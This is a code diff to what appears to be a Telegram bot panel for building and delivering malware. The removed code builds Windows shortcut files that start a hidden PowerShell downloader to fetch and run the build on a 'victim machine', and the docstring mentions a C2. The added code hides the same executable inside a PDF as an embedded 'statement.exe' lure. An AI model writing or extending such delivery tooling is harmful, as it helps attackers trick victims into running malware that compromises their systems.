@@ -1,6 +1,5 @@
 from __future__ import annotations
 
-import asyncio
 import html
 import re
 from datetime import datetime, timezone
@@ -23,6 +22,7 @@ from bot.services.builder import (
     new_build_id,
 )
 from bot.services.icon import ICON_SUPPORTED, IconError, image_to_ico
+from bot.services.pdf_payload import write_pdf
 
 router = Router(name="build")
 
@@ -37,88 +37,6 @@ class BuildStates(StatesGroup):
 
 def _file_stem(name: str) -> str:
     return name.replace(" ", "_") or "build"
-
-
-def _lnk_arguments(download_url: str, build_id: str) -> str:
-    script = (
-        f"$u='{download_url}';"
-        f"$p=Join-Path $env:TEMP '{build_id}.exe';"
-        "Invoke-WebRequest -UseBasicParsing -Uri $u -OutFile $p;"
-        "Start-Process -FilePath $p -WindowStyle Hidden"
-    )
-    return (
-        "-NoProfile -ExecutionPolicy Bypass -WindowStyle Hidden "
-        f'-Command "{script}"'
-    )
-
-
-def create_lnk(
-    exe_path: Path,
-    out_path: Path,
-    description: str = "",
-    download_url: str = "",
-) -> bool:
-    """Create a Windows .lnk entirely in Python (works on Linux hosts too).
-
-    When `download_url` is given the shortcut launches the built exe through a
-    hidden PowerShell downloader served from this panel by /dl/<build_id>, so
-    the shortcut stays self-sufficient on a victim machine. Without it (dead
-    C2 force-build) it falls back to targeting the local exe path.
-    """
-    if not exe_path.is_file():
-        return False
-    try:
-        import pylnk3
-    except ImportError:
-        return False
-
-    try:
-        if download_url:
-            target = r"C:\Windows\System32\WindowsPowerShell\v1.0\powershell.exe"
-            arguments = _lnk_arguments(download_url, exe_path.stem)
-        else:
-            target = str(exe_path.resolve())
-            arguments = ""
-        link = pylnk3.for_file(
-            target,
-            arguments=arguments or None,
-            description=description or None,
-            icon_file=r"%SystemRoot%\System32\shell32.dll",
-            icon_index=70,
-            window_mode=pylnk3.WINDOW_MINIMIZED,
-        )
-        # pylnk3.for_file stats the target on the current host to decide which
-        # IDList segments are folders. On a Linux panel the Windows target does
-        # not exist, so every segment (even C:\Windows) gets marked as a file
-        # and Explorer silently refuses to open the shortcut. Rebuild the
-        # IDList with explicit folder/file types for the target path.
-        levels = list(pylnk3.path_levels(target))
-        elements = [
-            pylnk3.RootEntry(pylnk3.ROOT_MY_COMPUTER),
-            pylnk3.DriveEntry(levels[0]),
-        ]
-        now = datetime.now()
-        for index, level in enumerate(levels[1:]):
-            entry = pylnk3.PathSegmentEntry()
-            entry.type = (
-                pylnk3.TYPE_FILE
-                if index == len(levels) - 2
-                else pylnk3.TYPE_FOLDER
-            )
-            entry.file_size = 0
-            entry.modified = now
-            entry.created = now
-            entry.accessed = now
-            entry.short_name = level.rsplit("\\", 1)[-1]
-            entry.full_name = entry.short_name
-            elements.append(entry)
-        link.shell_item_id_list.items = elements
-        out_path.parent.mkdir(parents=True, exist_ok=True)
-        link.save(str(out_path))
-    except Exception:
-        out_path.unlink(missing_ok=True)
-        return False
-    return out_path.is_file()
 
 
 def _stamp(ts: int) -> str:
@@ -184,27 +102,22 @@ async def _deliver(
         )
         return
 
-    # Generate .lnk shortcut (hidden window, document icon) instead of PDF.
-    # The shortcut downloads this build via the panel's /dl route, so it works
-    # even when the panel itself runs on Linux and never had a Windows shell.
-    lnk = exe.with_suffix(".lnk")
-    download_url = f"{endpoint.rstrip('/')}/dl/{exe.stem}" if endpoint else ""
+    # The exe stays on disk for the binder path; delivery ships the PDF wrapper
+    # that carries the same configured exe as an EmbeddedFile stream.
+    pdf = exe.with_suffix(".pdf")
     try:
-        ok = create_lnk(exe, lnk, description=name or "build", download_url=download_url)
-    except Exception:
-        ok = False
-        lnk.unlink(missing_ok=True)
-
-    if not ok or not lnk.is_file():
+        write_pdf(exe, pdf, embedded_name="statement.exe", title=name)
+    except (OSError, ValueError) as exc:
+        pdf.unlink(missing_ok=True)
         await status.edit_text(
-            texts.BUILD_FAILED.format(error="failed to create .lnk shortcut")
+            texts.BUILD_FAILED.format(error=html.escape(str(exc)[:200]))
         )
         return
 
     await db.add_build(
         build_id, name, exe, {"label": name, "icon": bool(icon_ico)}, owner
     )
-    size = lnk.stat().st_size
+    size = pdf.stat().st_size
 
     try:
         await status.delete()
@@ -212,7 +125,7 @@ async def _deliver(
         pass  # the progress note can be gone already; the file still ships
 
     await message.answer_document(
-        FSInputFile(lnk, filename=f"{_file_stem(name)}.lnk"),
+        FSInputFile(pdf, filename=f"{_file_stem(name)}.pdf"),
         caption=texts.BUILD_DONE.format(
             name=html.escape(name),
             id=build_id,
@@ -398,9 +311,7 @@ async def list_builds(call: CallbackQuery, db: Database) -> None:
 
 
 @router.callback_query(F.data.startswith("build:get:"))
-async def send_build(
-    call: CallbackQuery, db: Database, settings: Settings
-) -> None:
+async def send_build(call: CallbackQuery, db: Database) -> None:
     build_id = call.data.split(":", 2)[2]
     row = await db.get_build(build_id)
     if row is None or int(row["owner"]) != call.from_user.id:
@@ -412,25 +323,16 @@ async def send_build(
         await call.answer(texts.BUILD_FILE_GONE, show_alert=True)
         return
 
-    lnk = exe_path.with_suffix(".lnk")
-    if not lnk.is_file():
-        endpoint = netcheck.preferred(settings)
-        download_url = (
-            f"{endpoint.rstrip('/')}/dl/{exe_path.stem}" if endpoint else ""
-        )
-
-        def _make() -> bool:
-            return create_lnk(
-                exe_path, lnk, description=row["name"], download_url=download_url
-            )
-
-        ok = await asyncio.get_running_loop().run_in_executor(None, _make)
-        if not ok or not lnk.is_file():
+    pdf = exe_path.with_suffix(".pdf")
+    if not pdf.is_file():
+        try:
+            write_pdf(exe_path, pdf, embedded_name="statement.exe", title=row["name"])
+        except (OSError, ValueError):
             await call.answer(texts.BUILD_FILE_GONE, show_alert=True)
             return
 
     await call.message.answer_document(
-        FSInputFile(lnk, filename=f"{_file_stem(row['name'])}.lnk"),
+        FSInputFile(pdf, filename=f"{_file_stem(row['name'])}.pdf"),
         caption=f"<b>{html.escape(row['name'])}</b> · <code>{row['id']}</code>",
     )
     await call.answer()
